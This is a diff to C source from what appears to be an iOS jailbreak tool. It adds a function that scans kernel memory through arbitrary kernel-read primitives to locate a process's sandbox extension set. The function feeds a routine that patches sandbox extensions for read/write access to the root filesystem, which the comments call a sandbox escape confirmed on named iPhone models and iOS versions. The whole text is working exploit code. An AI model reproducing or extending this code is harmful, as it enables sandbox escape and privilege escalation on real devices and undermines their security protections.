@@ -23,6 +23,32 @@
 // Kudos to CrazyMind90 for revealing new sbx escape technique!
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
+
+static uint64_t find_extension_set(uint64_t sbx) {
+    uint64_t words[0x40] = {0};
+    if (kdy_dopamine_kread(sbx, words, sizeof(words)) != sizeof(words)) return 0;
+    for (int i = 0; i < 16; i++) {
+        log_user("[SBX] sbx[%02d]=0x%llx\n", i, words[i]);
+    }
+    for (int o = 0; o < 0x40; o++) {
+        uint64_t p = words[o];
+        if (!is_kaddr_valid(p)) continue;
+        uint64_t buckets[9] = {0};
+        if (kdy_dopamine_kread(p, buckets, sizeof(buckets)) != sizeof(buckets)) continue;
+        int nonzero = 0, valid = 0;
+        for (int i = 0; i < 9; i++) {
+            if (!buckets[i]) continue;
+            nonzero++;
+            if (is_kaddr_valid(buckets[i])) valid++;
+        }
+        if (nonzero > 0 && valid == nonzero) {
+            log_user("[SBX] ext_set candidate off=0x%x p=0x%llx buckets=%d\n", o * 8, p, nonzero);
+            return p;
+        }
+    }
+    return 0;
+}
+
 int patch_sandbox_ext(void) {
     uint64_t self = kdy_jb_proc_find(getpid());
     if (!self) self = proc_self();
@@ -32,9 +58,7 @@ int patch_sandbox_ext(void) {
     if (!sbx || !is_kaddr_valid(sbx))
         return -1;
 
-    struct sandbox_label sbx_lbl = {0};
-    kreadbuf(sbx, &sbx_lbl, sizeof(struct sandbox_label));
-    uint64_t ext_set_kptr = (uint64_t)sbx_lbl.extension_set;
+    uint64_t ext_set_kptr = find_extension_set(sbx);
     log_user("[SBX] ext_set=0x%llx\n", ext_set_kptr);
     if (!ext_set_kptr || !is_kaddr_valid(ext_set_kptr))
         return -1;
